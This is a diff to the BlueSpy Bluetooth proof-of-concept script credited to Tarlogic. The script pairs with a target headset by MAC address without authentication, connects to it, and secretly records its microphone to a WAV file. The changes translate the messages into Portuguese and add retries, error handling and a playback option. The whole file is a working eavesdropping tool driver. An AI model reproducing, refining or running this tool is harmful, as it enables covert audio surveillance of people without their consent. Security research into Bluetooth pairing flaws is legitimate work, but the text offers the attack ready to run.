@@ -1,94 +1,96 @@
 #!/usr/bin/env python3
 
 import argparse
+import time
 from interface import bcolors, color_print, log_info, log_warn, input_yn
 from core import connect, BluezTarget, BluezAddressType, pair, record, playback
-import time
 
 def main():
-    # Cool banner...
+    # Banner
     color_print(bcolors.HEADER, "░█▀▄░█░░░█░█░█▀▀░█▀▀░█▀█░█░█░")
     color_print(bcolors.HEADER, "░█▀▄░█░░░█░█░█▀▀░▀▀█░█▀▀░░█░░")
     color_print(bcolors.HEADER, "░▀▀░░▀▀▀░▀▀▀░▀▀▀░▀▀▀░▀░░░░▀░░")
     color_print(bcolors.HEADER, "░▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀░")
-    print(f"Bluetooth audio recording tool by {bcolors.HEADER}Tarlogic{bcolors.ENDC}")
+    print(f"Bluetooth audio recording tool by {bcolors.HEADER}Tarlogic{bcolors.ENDC} (updated for 2026)")
 
-    # Parse command line arguments...
+    # Argumentos
     parser = argparse.ArgumentParser(
-        prog="No interaction recording",
-        description="Try to pair to a device, connect to it and record sound without user interaction",
+        prog="BlueSpy",
+        description="Tenta parear, conectar e gravar áudio de dispositivo Bluetooth sem interação do usuário",
     )
     parser.add_argument(
-        "-a",
-        "--target-address",
-        help="Target device MAC address",
+        "-a", "--target-address",
+        help="Endereço MAC do dispositivo alvo (ex: AA:BB:CC:DD:EE:FF)",
         required=True,
         dest="address",
     )
     parser.add_argument(
-        "-t",
-        "--target-address-type",
-        help="Target device MAC address type",
+        "-t", "--target-address-type",
+        help="Tipo de endereço MAC",
         dest="address_type",
         type=lambda t: BluezAddressType[t],
         choices=list(BluezAddressType),
         default=BluezAddressType.BR_EDR,
     )
     parser.add_argument(
-        "-f",
-        "--file",
-        help="File to store recorded audio",
+        "-f", "--file",
+        "-o", "--outfile",  # Adicionado alias -o para compatibilidade com seu teste
+        help="Arquivo para salvar o áudio gravado (WAV)",
         dest="outfile",
         default="recording.wav",
     )
     parser.add_argument(
-        "-s",
-        "--sink",
-        help="Sink to play the audio back",
+        "-s", "--sink",
+        help="Sink de áudio para playback (ex: nome via pactl list sinks short)",
         dest="sink",
-        default="alsa_output.pci-0000_00_05.0.analog-stereo",
+        default="alsa_output.pci-0000_00_05.0.analog-stereo",  # Default genérico; ajuste se precisar
     )
     parser.add_argument(
-        "-v",
-        "--verbose",
-        help="Show verbose output",
+        "-v", "--verbose",
+        help="Mostra saída detalhada",
         dest="verbose",
-        default=False,
-        action='store_true'
+        action="store_true",
     )
     args = parser.parse_args()
 
-    # Convert args to target
+    # Cria o target
     target = BluezTarget(args.address, args.address_type)
 
-    # Run the PoC!
-    log_info(f"Avoiding authentication with {args.address}...")
-    log_info(f"Generating shared key...")
+    log_info(f"Tentando parear sem autenticação com {args.address}...")
     paired = pair(target, verbose=args.verbose)
     if not paired:
-        log_warn(f"Authentication error while trying to pair")
-        log_warn(f"The device probably is not vulnerable...")
+        log_warn("Falha no pairing. O dispositivo provavelmente não é vulnerável ou exige interação.")
         return
-    log_warn(f"Key generated")
-    log_info(f"The device is vulnerable!")
 
-    time.sleep(1)
+    log_info("Dispositivo vulnerável detectado! Par pairing bem-sucedido.")
 
-    log_info(f"Establishing connection...")
-    connect(target, verbose=args.verbose)
+    time.sleep(1.5)
 
-    time.sleep(3)
+    log_info("Estabelecendo conexão de áudio...")
+    connected = connect(target, verbose=args.verbose)
+    if not connected:
+        log_warn("Falha na conexão. Verifique se o dispositivo está próximo e no modo pairing.")
+        return
 
-    log_info(f"Starting audio recording...")
-    log_warn(f"Recording!")
-    record(target, outfile=args.outfile, verbose=args.verbose)
+    time.sleep(4)  # Delay extra para estabilidade em BlueZ/PipeWire recentes
 
-    log_warn(f"Recording stored in \"{args.outfile}\"")
-    play_back = input_yn("Play audio back?")
+    log_info(f"Iniciando gravação de áudio para '{args.outfile}'...")
+    log_warn("GRAVANDO! Fale no microfone do headset. Ctrl+C para parar.")
+    try:
+        record(target, outfile=args.outfile, verbose=args.verbose)
+    except KeyboardInterrupt:
+        log_info("Gravação interrompida pelo usuário.")
+    except Exception as e:
+        log_warn(f"Erro durante gravação: {e}")
+
+    log_info(f"Gravação salva em \"{args.outfile}\"")
+    
+    play_back = input_yn("Reproduzir o áudio gravado agora?")
     if play_back:
+        log_info(f"Reproduzindo em sink '{args.sink}'...")
         playback(args.sink, args.outfile, verbose=args.verbose)
-    log_info(f"Exiting")
 
+    log_info("Finalizando...")
 
 if __name__ == "__main__":
     main()
